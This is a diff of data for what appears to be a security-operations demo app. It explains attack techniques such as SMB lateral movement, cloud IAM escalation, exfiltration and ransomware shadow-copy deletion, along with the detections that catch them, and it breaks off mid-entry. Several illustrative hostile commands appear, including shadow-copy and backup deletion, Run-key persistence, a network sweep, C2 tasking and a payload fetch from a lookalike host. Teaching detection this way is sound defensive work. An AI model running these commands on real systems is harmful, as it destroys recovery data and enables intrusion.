+ summary:"A workstation reached into a production server's hidden administrative share. The intrusion is spreading from a low-value endpoint toward a crown-jewel asset — the step that turns one compromised laptop into an estate-wide incident.",
+ wire:`Windows exposes hidden shares — <code>ADMIN$</code>, <code>C$</code>, <code>IPC$</code> — reachable over SMB on port 445 by any account with local administrator rights on the target:
+
+<span class="c">ws-emea-207 ──▶ sql-prod-02:445
+   SMB2 SESSION_SETUP    (auth as svc-backup)
+   SMB2 TREE_CONNECT     \\\\sql-prod-02\\ADMIN$      ← the tell
+   SMB2 CREATE / WRITE   svcbin.exe
+   → remote service created and started</span>
+
+Workstation-to-server SMB is normal. Workstation-to-server <b>ADMIN$</b> is not — ordinary file access uses named shares, so a tree-connect to an administrative share is a high-fidelity indicator.`,
+ code:`Remote execution over SMB is a well-trodden pattern, and the canonical implementation is what PsExec does: copy a binary to <code>ADMIN$</code>, register it as a service over the service-control pipe, start it, then delete the artefacts. Variants swap the execution primitive for WMI, scheduled tasks, or WinRM to change the telemetry they leave behind.
+
+All of them depend on <b>credential reuse</b> — the same local administrator password across many machines. That is why credential hygiene, not detection, is the real control here.`,
+ payload:`{
+  "sensor":   "suricata-core-2",
+  "event_id": "ids-88502",
+  "signature":"LATERAL_SMB_ADMIN",
+  "msg":      "ADMIN$ share access ws-emea-207 -> sql-prod-02",
+  "src_ip":   "10.0.9.207",
+  "dst_ip":   "10.0.2.31",
+  "dest_host":"sql-prod-02.corp.local",
+  "severity": "high",
+  "ts":       "@now"
+}`,
+ detect:`Both addresses are private, so this alert produces <b>no indicators at all</b> — it correlates entirely on assets. Crucially <code>dest_host</code> is <code>sql-prod-02</code>, criticality <b>5</b>, and asset criticality is a direct term in the severity score. This is the alert that pushes the incident toward <em>critical</em>.`,
+ why:`It shows why asset context beats raw alert severity. The packet pattern is unremarkable; the fact that the destination is a crown-jewel database is what matters.`,
+ fp:"Software deployment tools, backup agents and remote administration legitimately use admin shares — typically from known management servers, which is how they are tuned out."
+},
+
+/* ============================ CLOUD PRIV-ESC / EVASION ============================ */
+{
+ id:"IAM_POLICY_ESCALATION", tactic:"Privilege Escalation", att:"T1098.003", attName:"Account Manipulation: Additional Cloud Roles",
+ sensor:"Cloud audit", sev:"high", scenarios:["cloud_exfil"],
+ title:"IAM role granted additional privileges",
+ summary:"A service role quietly gained more permissions than it had a minute ago. In cloud environments this is the equivalent of privilege escalation on a host — and it is usually done through entirely legitimate API calls.",
+ wire:`Again a control-plane event, not traffic. The audit record names the actor, the target and the change:
+
+<span class="c">eventName:       AttachRolePolicy
+userIdentity:    iam-role/ci-deployer
+requestParameters:
+   roleName:     ci-deployer
+   policyArn:    arn:aws:iam::aws:policy/AdministratorAccess
+sourceIPAddress: 198.51.100.77
+</span>
+
+Attaching <code>AdministratorAccess</code> to a build role is the cloud-native equivalent of adding a user to Domain Admins.`,
+ code:`Cloud privilege escalation is rarely an exploit; it is the abuse of over-broad permissions that already exist. A role permitted to modify IAM can grant itself anything — the classic <code>iam:PassRole</code> and <code>iam:AttachRolePolicy</code> chains. Attack tooling largely automates <em>discovery</em> of these paths: enumerate what the current identity may do, then compute a route to administrator.
+
+The defence is preventative rather than detective: least privilege, permission boundaries, and separating who may change IAM from who may use it.`,
+ payload:`{
+  "provider": "aws",
+  "event_id": "ct-99245",
+  "rule":     "IAM_POLICY_ESCALATION",
+  "principal":"iam-role/ci-deployer",
+  "source_ip":"198.51.100.77",
+  "resource": "iam-role/ci-deployer",
+  "region":   "eu-west-9",
+  "time":     "@now"
+}`,
+ detect:`When <code>resource</code> starts with <code>iam-</code> or <code>s3://</code> the normalizer treats the <b>resource</b> as the asset rather than the principal — so this maps to <code>iam-role/ci-deployer</code> (criticality 4). The source IP scores 71 in the intel pack (<em>tor-exit</em>), and the rule is on the high-signal list, so an incident opens immediately.`,
+ why:`It opens the cloud-exfiltration chain and demonstrates queue routing: cloud-source alerts at high severity route to <code>cloud-sec</code>, not the general SOC queue.`,
+ fp:"Legitimate infrastructure-as-code deployments modify IAM constantly. Distinguishing factors are who ran it, from where, and whether it went through the normal pipeline."
+},
+{
+ id:"DISABLED_LOGGING", tactic:"Defense Evasion", att:"T1562.008", attName:"Impair Defenses: Disable Cloud Logs",
+ sensor:"Cloud audit", sev:"high", scenarios:["cloud_exfil"],
+ title:"Cloud audit logging disabled",
+ summary:"Someone turned off the recorder. Immediately after gaining privileges, the attacker stops the audit trail that would document what happens next — a deliberate, high-confidence act of evasion.",
+ wire:`The last event the log records is its own shutdown:
+
+<span class="c">eventName:       StopLogging
+requestParameters:
+   name:         cloudtrail/main
+userIdentity:    iam-role/ci-deployer
+sourceIPAddress: 198.51.100.77
+→ subsequent API activity is NOT recorded</span>
+
+This creates the forensic blind spot that makes cloud incident response so painful: the theft happens in the gap.`,
+ code:`A single API call, or a subtler variant — deleting the trail, excluding specific event types, revoking the log bucket's write permission, or pointing the trail at a bucket the responders cannot read. Sophisticated operators prefer the quiet options because <code>StopLogging</code> is so obviously alarming.
+
+The countermeasure is architectural: ship logs to an account the workload identity cannot touch, so disabling them locally changes nothing.`,
+ payload:`{
+  "provider": "aws",
+  "event_id": "ct-99251",
+  "rule":     "DISABLED_LOGGING",
+  "principal":"iam-role/ci-deployer",
+  "source_ip":"198.51.100.77",
+  "resource": "cloudtrail/main",
+  "region":   "eu-west-9",
+  "time":     "@now"
+}`,
+ detect:`Correlation attaches it to the open cloud incident through the <b>shared source IP</b> and the shared principal. Its contribution to scoring is the <code>defense-evasion</code> tactic, which carries a fixed weight in the deterministic model — evasion is treated as inherently suspicious regardless of what else is present.`,
+ why:`Very few legitimate workflows disable audit logging. It is the closest thing in the demo to an unambiguous signal, and a good illustration that not all alerts deserve equal scepticism.`,
+ fp:"Genuine trail reconfiguration during migrations. Rare enough that alerting on every occurrence is normally sustainable."
+},
+
+/* ============================ COLLECTION / EXFIL / IMPACT ============================ */
+{
+ id:"S3_MASS_DOWNLOAD", tactic:"Collection", att:"T1530", attName:"Data from Cloud Storage",
+ sensor:"Cloud audit", sev:"high", scenarios:["cloud_exfil"],
+ title:"Bulk object download from cloud storage",
+ summary:"Thousands of objects read from a finance bucket in a single burst. The data is being gathered — staged for removal — and the volume is what distinguishes it from ordinary application access.",
+ wire:`Individually every request is a legitimate, authenticated <code>GetObject</code>. The signal is aggregate:
+
+<span class="c">GetObject s3://corp-finance-exports/2026/01/export-0001.csv
+GetObject s3://corp-finance-exports/2026/01/export-0002.csv
+…  3,120 objects in ~4 minutes
+principal: iam-role/ci-deployer   (a build role, reading finance data)</span>
+
+Two anomalies stack: the <b>rate</b>, and the <b>identity</b> — a deployment role has no business reading finance exports at all.`,
+ code:`Collection tooling is mundane: list the bucket, then fetch concurrently with a worker pool. Cloud SDKs and the vendor CLIs already do this well, so attackers rarely write anything custom. Refinements aim at staying under detection thresholds — throttling, spreading across regions, or filtering to only high-value objects to reduce volume.`,
+ payload:`{
+  "provider":    "aws",
+  "event_id":    "ct-99268",
+  "rule":        "S3_MASS_DOWNLOAD",
+  "principal":   "iam-role/ci-deployer",
+  "source_ip":   "198.51.100.77",
+  "resource":    "s3://corp-finance-exports",
+  "object_count":3120,
+  "region":      "eu-west-9",
+  "time":        "@now"
+}`,
+ detect:`The <code>s3://</code> resource becomes the asset — criticality <b>5</b>, the finance bucket. Combined with the already-hot source IP and the <code>collection</code> tactic, the incident's score climbs into the critical band.`,
+ why:`It shows the ontology treating a storage bucket as a first-class asset with its own criticality, exactly like a server. Blast radius is about data, not just hosts.`,
+ fp:"Analytics jobs, backups, and data-lake syncs read in bulk by design. Baselining per principal is the practical control."
+},
+{
+ id:"S3_EXFIL_EXTERNAL", tactic:"Exfiltration", att:"T1567", attName:"Exfiltration Over Web Service",
+ sensor:"Cloud audit", sev:"critical", scenarios:["cloud_exfil"],
+ title:"Data transferred to an external destination",
+ summary:"Roughly 18 GB left the environment for an address that has nothing to do with the business. This is the point at which an intrusion becomes a breach — with disclosure obligations attached.",
+ wire:`The transfer leaves both a control-plane record and a large egress flow:
+
+<span class="c">principal:  iam-role/ci-deployer
+resource:   s3://corp-finance-exports
+dest_ip:    198.51.100.23        ← ransomware-affiliate infrastructure
+bytes_out:  18,730,442,100       (~18.7 GB)
+region:     eu-west-9</span>
+
+Egress volume is the classic detection, but it is increasingly weak: attackers prefer sanctioned services — cloud storage providers, code hosts, collaboration platforms — because that traffic is allowed and encrypted by default.`,
+ code:`Exfiltration engineering is about looking ordinary. Archive and compress, split into chunks small enough to avoid size alarms, and push over a protocol already permitted outbound — HTTPS to a well-known SaaS host is ideal. Some crews stage data in a bucket of their own within the same provider, so the traffic never leaves the cloud region and egress alerts never fire.
+
+The most effective control is not detection but <b>egress policy</b>: restricting which destinations a workload role may reach at all.`,
+ payload:`{
+  "provider":  "aws",
+  "event_id":  "ct-99290",
+  "rule":      "S3_EXFIL_EXTERNAL",
+  "principal": "iam-role/ci-deployer",
+  "source_ip": "198.51.100.77",
+  "resource":  "s3://corp-finance-exports",
+  "dest_ip":   "198.51.100.23",
+  "bytes_out": 18730442100,
+  "region":    "eu-west-9",
+  "time":      "@now"
+}`,
+ detect:`This is the one cloud payload carrying <b>two</b> IP indicators — <code>source_ip</code> (role: <em>source_ip</em>) and <code>dest_ip</code> (role: <em>exfil_dest</em>). The destination scores 95 in the intel pack — <em>ransomware-infra, lockbit-affiliate</em> — the highest in the demo, and the <code>exfiltration</code> tactic carries the heaviest weight in the scoring model.`,
+ why:`It produces the demo's clearest critical incident and generates a <code>block_ip</code> containment proposal for the exfiltration destination — the approval most obviously worth granting.`,
+ fp:"Legitimate data sharing with partners looks the same from volume alone. Destination reputation and whether the transfer was scheduled carry the decision."
+},
+{
+ id:"SHADOW_COPY_DELETE", tactic:"Impact", att:"T1490", attName:"Inhibit System Recovery",
+ sensor:"EDR", sev:"critical", scenarios:["ransomware_precursor"],
+ title:"Volume shadow copies deleted",
+ summary:"Windows' built-in restore points were destroyed on a production database server. There is essentially one reason to do this: to make sure the victim cannot recover without paying. Encryption normally follows within minutes.",
+ wire:`Local again, and unmistakable in process telemetry:
+
+<span class="c">vssadmin.exe delete shadows /all /quiet
+   ├─ /all    every restore point on the volume
+   └─ /quiet  suppress the confirmation prompt
+
+commonly paired with:
+   wbadmin delete catalog -quiet
+   bcdedit /set recoveryenabled No</span>
+
+The <code>/all /quiet</code> combination is the signature — administrators pruning space delete specific old copies, not everything silently.`,
+ code:`Ransomware families converged on this step because it dramatically improves payment rates. It is usually one of the first actions after gaining privilege on a target, executed through the operating system's own tools — no custom code, nothing for a scanner to match, which is exactly why behavioural detection matters more than file inspection here.
+
+Modern defences invert the problem: immutable or offline backups the attacker's credentials simply cannot reach.`,
+ payload:`{
+  "sensor_id":  "edr-0212",
+  "host":       "sql-prod-02.corp.local",
+  "rule":       "SHADOW_COPY_DELETE",
+  "process":    "vssadmin.exe delete shadows /all /quiet",
+  "sha256":     null,
+  "user":       "svc-backup",
+  "detected_at":"@now"
+}`,
+ detect:`No hash, so no indicator — it correlates on the <code>sql-prod-02</code> asset, the same server the SMB lateral movement targeted. The <code>impact</code> tactic carries the maximum tactic weight, and combined with criticality 5 this reliably lands the incident in the <b>critical</b> band.`,
+ why:`It is the climax of the ransomware chain and the strongest argument for the approval gate: the correct response is to isolate the host immediately, but isolating a production database is itself disruptive — so a human decides, with the evidence in front of them.`,
+ fp:"Backup software genuinely prunes shadow copies. The <code>/all /quiet</code> pattern and the account performing it are the discriminators — note this demo's alert runs as <code>svc-backup</code>, deliberately ambiguous."
+}
+];
+
+/* Per-threat topology data: nodes (machines), edges (connections), and the
+   detail shown when either is clicked. x/y are percentages of the canvas. */
+const TOPO = {
+
+PORT_SCAN_INTERNAL:{
+ nodes:[
+  {id:"scan",label:"SaaS monitor",sub:"203.0.113.5",kind:"ext",x:8,y:46},
+  {id:"fw",label:"Edge firewall",sub:"permit 10.0.0.0/24",kind:"net",x:32,y:46},
+  {id:"ids",label:"suricata-core-1",sub:"IDS · span port",kind:"sensor",x:56,y:14},
+  {id:"gw",label:"vpn-gw-01",sub:"10.0.4.10 · crit 4",kind:"host",x:56,y:62},
+  {id:"net",label:"10.0.0.0/24",sub:"254 hosts probed",kind:"net",x:82,y:62}],
+ edges:[
+  {from:"scan",to:"fw",label:"TCP SYN ×254"},
+  {from:"fw",to:"gw",label:"port sweep"},
+  {from:"gw",to:"net",label:"sweep continues"},
+  {from:"fw",to:"ids",label:"mirrored traffic",dash:1}],
+ detail:{
+  scan:{t:"The scanning host",r:"A commercial monitoring service that legitimately probes the estate. Its address is public, so Aegis keeps it as an indicator — but the intel pack scores it 4/100, <em>saas-provider</em>.",c:`# what a sweep looks like from this host
+nmap -sS -Pn -p 1-1024 10.0.0.0/24 --max-rate 500
+#  -sS  half-open: send SYN, never ACK
+#  -Pn  skip host discovery
+# 254 hosts x 1024 ports, completes in ~90s`},
+  fw:{t:"Edge firewall",r:"Passes the traffic because the source is allow-listed for monitoring, and mirrors every packet to the IDS span port. The firewall makes no detection decision.",c:`# allow-list entry that lets the sweep through
+permit tcp host 203.0.113.5 10.0.0.0 0.0.0.255
+# span/mirror to the sensor
+monitor session 1 source vlan 40 destination interface Gi1/0/48`},
+  ids:{t:"The sensor that raises the alert",r:"Counts distinct destination ports per source in a sliding window. Above the threshold it emits one event — not one per packet.",c:`# Suricata-style threshold: 100 new flows in 60s from one source
+alert tcp any any -> $HOME_NET any (
+  flags:S;
+  threshold: type both, track by_src, count 100, seconds 60;
+  msg:"PORT_SCAN_INTERNAL";
+  sid:90001;
+)`},
+  gw:{t:"vpn-gw-01",r:"The first host probed. Nothing is compromised — it answers SYN/ACK on open ports and RST on closed ones, which is exactly how the scanner maps it.",c:`# what the target's own log shows: almost nothing.
+# Half-open scans never complete the handshake, so no
+# application-level session is ever created or logged.
+ss -tan | grep SYN-RECV | wc -l    # transient, then gone`},
+  net:{t:"The scanned subnet",r:"254 addresses, each probed across a port range. The breadth is the signal; any single probe is unremarkable.",c:`# the shape a defender queries for
+SELECT src_ip, COUNT(DISTINCT dst_port) AS ports,
+       COUNT(DISTINCT dst_ip)   AS hosts
+FROM flows WHERE ts > now() - interval '5 min'
+GROUP BY src_ip HAVING ports > 100;`}},
+ edgeDetail:{
+  "scan>fw":{t:"The sweep on the wire",r:"Each probe is a lone SYN with no completion. Legal TCP, repeated at volume.",c:`203.0.113.5:41xxx > 10.0.4.10:22   [S]  seq 0 win 1024
+10.0.4.10:22 > 203.0.113.5:41xxx    [S.] seq 0 ack 1     <- open
+203.0.113.5:41xxx > 10.0.4.10:23   [S]
+10.0.4.10:23 > 203.0.113.5:41xxx    [R.] rst             <- closed
+... 1024 ports, no ACK ever sent`},
+  "fw>ids":{t:"Span/mirror link",r:"A copy of every frame, out-of-band. The sensor is passive — it cannot block, only observe and report.",c:`# the sensor never sits inline; it reads a copy
+suricata -i Gi1/0/48 -c /etc/suricata/suricata.yaml
+# alerts -> eve.json -> shipper -> Aegis ingest webhook`}}
+},
+
+SSH_BRUTE_FORCE:{
+ nodes:[
+  {id:"atk",label:"Attacker",sub:"203.0.113.99 · rep 88",kind:"bad",x:8,y:46},
+  {id:"ids",label:"suricata-dmz-1",sub:"IDS · DMZ span",kind:"sensor",x:38,y:14},
+  {id:"gw",label:"vpn-gw-01",sub:"10.0.4.10 · sshd :22",kind:"host",x:38,y:62},
+  {id:"aegis",label:"Aegis ingest",sub:"n8n webhook",kind:"aegis",x:74,y:38}],
+ edges:[
+  {from:"atk",to:"gw",label:"84 failed auths / 90s"},
+  {from:"gw",to:"ids",label:"mirrored",dash:1},
+  {from:"ids",to:"aegis",label:"1 alert"}],
+ detail:{
+  atk:{t:"The attacking host",r:"Runs a credential-stuffing loop against exposed SSH. Reputation 88 in the intel pack — <em>ssh-bruteforce, scanner</em> — which is what lets correlation open an incident.",c:`# conceptually: a queue of leaked pairs, run concurrently
+for user, pw in wordlist:            # breach-derived, not random
+    try_ssh(target, user, pw, timeout=3)
+# real tooling adds back-off + source rotation so the
+# per-IP failure rate stays under a sensor threshold`},
+  gw:{t:"vpn-gw-01 — the target",r:"An internet-facing gateway running sshd. Its own auth log is the ground truth the IDS is inferring from.",c:`# /var/log/auth.log on the target
+sshd[2211]: Failed password for root from 203.0.113.99 port 51422
+sshd[2213]: Failed password for admin from 203.0.113.99 port 51424
+sshd[2216]: Failed password for invalid user oracle from 203.0.113.99
+# ... 84 lines in 90 seconds
+
+# the control that ends this technique outright:
+PasswordAuthentication no      # /etc/ssh/sshd_config
+PermitRootLogin no`},
+  ids:{t:"The DMZ sensor",r:"Cannot read the passwords — SSH encrypts after the handshake. It counts failed-auth sessions per source and fires once per window.",c:`alert ssh any any -> $HOME_NET 22 (
+  msg:"SSH_BRUTE_FORCE";
+  flow:to_server;
+  threshold: type threshold, track by_src, count 20, seconds 60;
+  sid:88411;
+)`},
+  aegis:{t:"Where it enters Aegis",r:"The normalizer keeps <code>src_ip</code> (public) as an indicator, drops <code>dst_ip</code> (RFC 1918), and maps <code>dest_host</code> to the asset.",c:`// n8n/workflows/aegis-ingest-alert.json — Normalize node
+const PRIVATE = v => /^10\\.|^192\\.168\\.|^172\\.(1[6-9]|2\\d|3[01])\\./.test(v);
+indicators: [
+  b.src_ip && !PRIVATE(b.src_ip) ? {value:b.src_ip, type:'ip', role:'src_ip'} : null,
+  b.dst_ip && !PRIVATE(b.dst_ip) ? {value:b.dst_ip, type:'ip', role:'dst_ip'} : null,
+].filter(Boolean)`}},
+ edgeDetail:{
+  "atk>gw":{t:"The brute-force flow",r:"Each attempt is a full TCP session that completes the SSH handshake, fails authentication, and closes.",c:`203.0.113.99 > 10.0.4.10:22  SYN
+             < SYN/ACK
+             > SSH-2.0-OpenSSH_8.9    (banner)
+             > KEXINIT / key exchange (now encrypted)
+             > userauth: password     <- content invisible to IDS
+             < USERAUTH_FAILURE
+             > FIN
+repeat x84 in 90s`},
+  "ids>aegis":{t:"Sensor → Aegis",r:"One HTTP POST carrying the normalized alert. The webhook path is static; the source system travels as a query parameter.",c:`POST /webhook/aegis-ingest?source=ids
+Content-Type: application/json
+
+{"sensor":"suricata-dmz-1","event_id":"ids-88411",
+ "signature":"SSH_BRUTE_FORCE","src_ip":"203.0.113.99",
+ "dest_host":"vpn-gw-01.corp.local","severity":"medium"}`}}
+},
+
+C2_BEACON_DETECTED:{
+ nodes:[
+  {id:"ws",label:"ws-emea-207",sub:"10.0.9.207 · infected",kind:"host",x:8,y:46},
+  {id:"prox",label:"Egress firewall",sub:"443 permitted",kind:"net",x:34,y:46},
+  {id:"ids",label:"suricata-core-2",sub:"flow analytics",kind:"sensor",x:34,y:12},
+  {id:"c2",label:"C2 server",sub:"203.0.113.66 · rep 92",kind:"bad",x:64,y:46},
+  {id:"op",label:"Operator",sub:"human, tasking",kind:"bad",x:88,y:46}],
+ edges:[
+  {from:"ws",to:"prox",label:"beacon 60s ±8%"},
+  {from:"prox",to:"c2",label:"TLS :443"},
+  {from:"c2",to:"op",label:"task queue"},
+  {from:"prox",to:"ids",label:"flow records",dash:1}],
+ edgeDetail:{
+  "ws>prox":{t:"The beacon rhythm",r:"Small, uniform, periodic. The variance of the gaps — not their length — is what betrays it.",c:`t+0.0s   POST /api/v2/status   1,204 B
+t+60.4s  POST /api/v2/status   1,198 B
+t+118.9s POST /api/v2/status   1,211 B
+t+181.2s POST /api/v2/status   1,203 B
+# mean 60.4s, stdev 2.1s  -> machine, not human
+# a browsing user's gaps: mean 47s, stdev 210s`},
+  "prox>c2":{t:"Egress to the C2",r:"Ordinary outbound HTTPS on a permitted port. Everything above TCP is encrypted; only the SNI, certificate and timing are visible.",c:`TLS ClientHello
+  SNI: cdn-updates-cache.example
+  JA3: 72a589da586865ae7e1b1a2b1f0f8b0e   <- client fingerprint
+certificate: CN=cdn-updates-cache.example, Let's Encrypt, age 6d
+# payload encrypted; detection rests on SNI reputation,
+# cert age, JA3 fingerprint and the timing distribution`},
+  "c2>op":{t:"Operator tasking",r:"The far side is a person queuing commands. The implant polls; it is never called inbound — which is why perimeter ingress rules do not help.",c:`# task queue the implant polls for
+{"id":"t-91","cmd":"shell","arg":"whoami /groups"}
+{"id":"t-92","cmd":"upload","arg":"psexec.exe"}
+{"id":"t-93","cmd":"lateral","arg":"10.0.2.31"}`},
+  "prox>ids":{t:"Flow records to the sensor",r:"The IDS clusters connections by source/destination pair and measures inter-arrival variance over hours.",c:`# beacon scoring, conceptually
+gaps = diff(timestamps(src,dst))
+score = 1 - (stdev(gaps) / mean(gaps))    # ->1.0 = perfectly periodic
+if score > 0.85 and count > 20: alert("C2_BEACON_DETECTED")`}},
+ detail:{
+  ws:{t:"The infected workstation",r:"Runs the implant started by the earlier MALWARE_EXECUTION step. Its internal address is dropped by the normalizer — private IPs are not enrichable.",c:`# implant loop, conceptually
+while True:
+    sleep(60 * random.uniform(0.92, 1.08))   # jitter
+    task = https_post(C2, beacon_payload())  # looks like telemetry
+    if task: run(task)`},
+  prox:{t:"Egress firewall",r:"Allows 443 outbound, as nearly every network must. This is why C2 hides in HTTPS rather than an exotic port.",c:`# the rule that makes the technique viable
+permit tcp 10.0.0.0/8 any eq 443
+# the control that would break it:
+#   egress allow-list by destination, not by port`},
+  ids:{t:"Flow-analytics sensor",r:"Statistical, not signature-based: it has no payload to match on, only the timing distribution and destination reputation.",c:`alert tls any any -> any 443 (
+  msg:"C2_BEACON_DETECTED";
+  flowbits:isset,beacon.periodic;
+  threshold: type threshold, track by_src, count 1, seconds 3600;
+  sid:88437;
+)`},
+  c2:{t:"The C2 server",r:"Scores 92 in the intel pack — <em>botnet-c2, cobalt-strike</em>. Any IP indicator at or above 70 triggers a <code>block_ip</code> containment proposal.",c:`// data/intel_pack.json
+"203.0.113.66": {
+  "malicious": true, "score": 92,
+  "tags": ["botnet-c2","cobalt-strike"],
+  "last_report": "2026-07-04"
+}`},
+  op:{t:"The human operator",r:"Distinguishes an intrusion from an infection: someone is adapting to what they find, which is why dwell time matters more than malware family.",c:`# typical operator sequence once a beacon lands
+whoami /groups          # what am I
+net group "Domain Admins" /domain
+nltest /dclist:corp     # where are the domain controllers
+# -> the next alert in this chain is lateral movement`}}
+},
+
+MALWARE_EXECUTION:{
+ nodes:[
+  {id:"cdn",label:"Delivery host",sub:"cdn-updates-cache.example",kind:"bad",x:8,y:22},
+  {id:"user",label:"d.keller",sub:"opens the file",kind:"user",x:8,y:70},
+  {id:"ws",label:"ws-emea-207",sub:"workstation · crit 2",kind:"host",x:40,y:46},
+  {id:"edr",label:"EDR agent",sub:"edr-4471",kind:"sensor",x:70,y:22},
+  {id:"disk",label:"%TEMP%",sub:"update_helper.exe",kind:"store",x:70,y:70}],
+ edges:[
+  {from:"cdn",to:"ws",label:"HTTPS download"},
+  {from:"user",to:"ws",label:"double-click"},
+  {from:"ws",to:"disk",label:"write + execute"},
+  {from:"ws",to:"edr",label:"process telemetry",dash:1}],
+ detail:{
+  cdn:{t:"Delivery infrastructure",r:"A lookalike CDN domain hosting the payload. Scores 86 in the intel pack — <em>malware-distribution, fake-update</em>.",c:`GET /flashupdate.msi HTTP/1.1
+Host: cdn-updates-cache.example
+# domain registered 6 days ago, valid TLS certificate.
+# Certificates prove nothing about intent — only that
+# someone controlled the domain for 60 seconds.`},
+  user:{t:"The user",r:"The technique is <em>User Execution</em> for a reason: the control that fails here is human, not technical. The file arrived looking like a routine update.",c:`# why it works: the filename and icon do the lying
+update_helper.exe        <- generic, plausible, unremarkable
+# common dressing:
+#   invoice_2026.pdf.exe  (extension hidden by default)
+#   right-to-left override to reverse the visible extension`},
+  ws:{t:"The endpoint",r:"Where attacker code first runs inside the estate. Criticality 2 — a low-value asset, which is exactly why it is the entry point.",c:`# process tree the EDR reconstructs
+explorer.exe
+ └─ update_helper.exe        (%TEMP%, unsigned, first-seen)
+     ├─ reg.exe add ...Run   -> PERSISTENCE_RUNKEY
+     └─ [network] 203.0.113.66:443 -> C2_BEACON_DETECTED`},
+  edr:{t:"The EDR agent",r:"Judges on hash, signature and behaviour. Because packers change bytes every build, behaviour carries most modern detections.",c:`{ "rule": "MALWARE_EXECUTION",
+  "signals": [
+    "unsigned binary executed from user-writable temp path",
+    "sha256 matches threat-intel corpus",
+    "process wrote autorun key within 2s of start",
+    "outbound TLS to newly-registered domain" ] }`},
+  disk:{t:"The file on disk",r:"<code>AppData\\Local\\Temp</code> is a normal browser download target and a very abnormal place to execute a signed application from — the path itself is evidence.",c:`C:\\Users\\d.keller\\AppData\\Local\\Temp\\update_helper.exe
+sha256 9f2c6a41d5e88f0d0f3a7c2be1b9455fbb1c9f30aa17c9db41e0b5a2f6f7c3de
+signed: no        first seen: 4 minutes ago
+# intel pack: score 91, family "RedLine-variant", tags [stealer]`}},
+ edgeDetail:{
+  "cdn>ws":{t:"Delivery",r:"An ordinary HTTPS GET. Encryption means the proxy sees the destination, not the payload.",c:`GET https://cdn-updates-cache.example/flashupdate.msi
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+200 OK  application/octet-stream  1,842,176 bytes`},
+  "ws>edr":{t:"Endpoint telemetry",r:"The agent streams process, file and network events to its console; the console raises one detection and ships it to Aegis.",c:`POST /webhook/aegis-ingest?source=endpoint
+{"sensor_id":"edr-4471","host":"ws-emea-207",
+ "rule":"MALWARE_EXECUTION",
+ "process":"C:\\Users\\d.keller\\AppData\\Local\\Temp\\update_helper.exe",
+ "sha256":"9f2c6a41...c3de","user":"d.keller"}`}}
+},
+
+PERSISTENCE_RUNKEY:{
+ nodes:[
+  {id:"proc",label:"update_helper.exe",sub:"running process",kind:"bad",x:10,y:46},
+  {id:"reg",label:"reg.exe",sub:"living-off-the-land",kind:"host",x:38,y:46},
+  {id:"hive",label:"HKCU ...\\Run",sub:"registry hive",kind:"store",x:66,y:46},
+  {id:"edr",label:"EDR agent",sub:"edr-4471",kind:"sensor",x:66,y:12}],
+ edges:[
+  {from:"proc",to:"reg",label:"spawns"},
+  {from:"reg",to:"hive",label:"writes value"},
+  {from:"reg",to:"edr",label:"observed",dash:1}],
+ detail:{
+  proc:{t:"The parent process",r:"The malware from the previous step. Persistence is its second act — a commitment that survives reboot and outlives the process.",c:`# why persist at all: the process will die.
+# reboot, patch, user logoff -> foothold gone.
+# a Run key costs one command and buys durability.`},
+  reg:{t:"reg.exe — living off the land",r:"A signed Microsoft binary doing the write. Nothing unusual is dropped, so file-based detection has nothing to match.",c:`reg.exe add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" ^
+   /v updhlp ^
+   /d "C:\\Users\\d.keller\\AppData\\Local\\Temp\\update_helper.exe" ^
+   /f
+# HKCU needs no admin rights. HKLM would, and is noisier.`},
+  hive:{t:"The registry hive",r:"Everything under this key runs at sign-in. A durable artefact — which makes it the most reliable thing to hunt for retrospectively.",c:`# hunt query across the estate
+Get-ItemProperty 'HKCU:\\...\\CurrentVersion\\Run' |
+  Where-Object { $_.PSObject.Properties.Value -match 'AppData|Temp' }
+
+# other mechanisms an attacker could pick instead:
+#   schtasks /create   |  New-Service  |  WMI subscription
+#   startup folder .lnk |  COM hijack`},
+  edr:{t:"The detection",r:"Correlates the write with its parent process. A Run key written by an installer is routine; one written by an unsigned temp binary is not.",c:`# what makes it a detection rather than an event
+parent  = unsigned, first-seen, %TEMP%
+target  = the same unsigned binary
+timing  = 2s after process start
+=> rule PERSISTENCE_RUNKEY
+
+# this payload carries sha256: null -> no indicator.
+# Aegis correlates it on the ASSET instead.`}},
+ edgeDetail:{
+  "reg>hive":{t:"The write",r:"A single value under the Run key. No file dropped, no network traffic — invisible to anything that is not watching the endpoint.",c:`RegSetValueEx(
+  HKEY_CURRENT_USER,
+  "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+  "updhlp", REG_SZ,
+  "C:\\Users\\d.keller\\AppData\\Local\\Temp\\update_helper.exe")`}}
+},
+
+LATERAL_SMB_ADMIN:{
+ nodes:[
+  {id:"ws",label:"ws-emea-207",sub:"10.0.9.207 · crit 2",kind:"bad",x:8,y:46},
+  {id:"sw",label:"Core switch",sub:"east-west traffic",kind:"net",x:34,y:46},
+  {id:"ids",label:"suricata-core-2",sub:"internal span",kind:"sensor",x:34,y:12},
+  {id:"sql",label:"sql-prod-02",sub:"10.0.2.31 · crit 5",kind:"crown",x:66,y:46},
+  {id:"share",label:"ADMIN$",sub:"hidden share",kind:"store",x:90,y:46}],
+ edges:[
+  {from:"ws",to:"sw",label:"SMB :445"},
+  {from:"sw",to:"sql",label:"session as svc-backup"},
+  {from:"sql",to:"share",label:"TREE_CONNECT"},
+  {from:"sw",to:"ids",label:"mirrored",dash:1}],
+ detail:{
+  ws:{t:"The beachhead",r:"A criticality-2 laptop. Worth nothing itself — valuable only as a launch point with credentials cached on it.",c:`# the enabling condition is credential reuse
+# same local admin password across the estate, or a
+# service account with rights everywhere.
+# The demo uses svc-backup: broad rights, weak oversight.`},
+  sw:{t:"East-west path",r:"Internal traffic that never crosses the perimeter. Networks with strong edge control and flat interiors fail exactly here.",c:`# the control that breaks lateral movement
+# segmentation: workstations may not initiate SMB to servers
+deny tcp 10.0.9.0/24 10.0.2.0/24 eq 445
+permit tcp host 10.0.5.10 10.0.2.0/24 eq 445   # mgmt server only`},
+  ids:{t:"Internal sensor",r:"Sees the SMB2 TREE_CONNECT. Workstation→server SMB is normal; workstation→server <em>ADMIN$</em> is not.",c:`alert smb any any -> $HOME_NET 445 (
+  msg:"LATERAL_SMB_ADMIN";
+  smb.share; content:"ADMIN$";
+  flow:to_server,established;
+  sid:88502;
+)`},
+  sql:{t:"sql-prod-02 — crown jewel",r:"Criticality <b>5</b>. Asset criticality is a direct term in the severity score, which is what pushes this incident toward critical.",c:`// app/main.py — triage context feeds the scorer
